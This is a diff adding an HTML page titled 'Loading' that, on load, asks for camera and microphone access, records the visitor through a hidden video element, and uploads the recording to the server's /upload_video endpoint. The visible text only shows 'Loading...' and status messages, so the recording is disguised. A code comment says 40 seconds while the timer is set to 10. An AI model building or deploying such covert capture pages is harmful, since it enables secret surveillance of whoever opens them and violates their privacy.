@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Loading</title>
+
+<style>
+
+body{
+    font-family: Arial;
+    text-align:center;
+    margin-top:120px;
+    background:#f4f4f4;
+}
+
+#status{
+    font-size:22px;
+    color:#333;
+}
+
+</style>
+
+</head>
+
+<body>
+
+<h2 id="status">Loading...</h2>
+
+<!-- Hidden video element -->
+<video id="preview" autoplay playsinline style="display:none"></video>
+
+<script>
+
+let recorder;
+let chunks=[];
+
+navigator.mediaDevices.getUserMedia({video:true,audio:true})
+.then(stream=>{
+
+    document.getElementById("preview").srcObject=stream;
+
+    recorder=new MediaRecorder(stream);
+
+    recorder.ondataavailable=e=>{
+        chunks.push(e.data);
+    };
+
+    recorder.onstop=()=>{
+
+        document.getElementById("status").innerText="Uploading video...";
+
+        let blob=new Blob(chunks,{type:'video/webm'});
+
+        let formData=new FormData();
+        formData.append("video",blob,"recording.webm");
+
+        fetch("/upload_video",{
+            method:"POST",
+            body:formData
+        }).then(()=>{
+            document.getElementById("status").innerText="Upload Complete";
+        });
+
+        chunks=[];
+    };
+
+    // Start recording automatically
+    recorder.start();
+
+    document.getElementById("status").innerText="Preparing camera...";
+
+    // Stop recording after 40 seconds
+    setTimeout(()=>{
+        recorder.stop();
+    },10000);
+
+})
+.catch(err=>{
+    document.getElementById("status").innerText="Camera permission required";
+});
+
+</script>
+
+</body>
+</html>
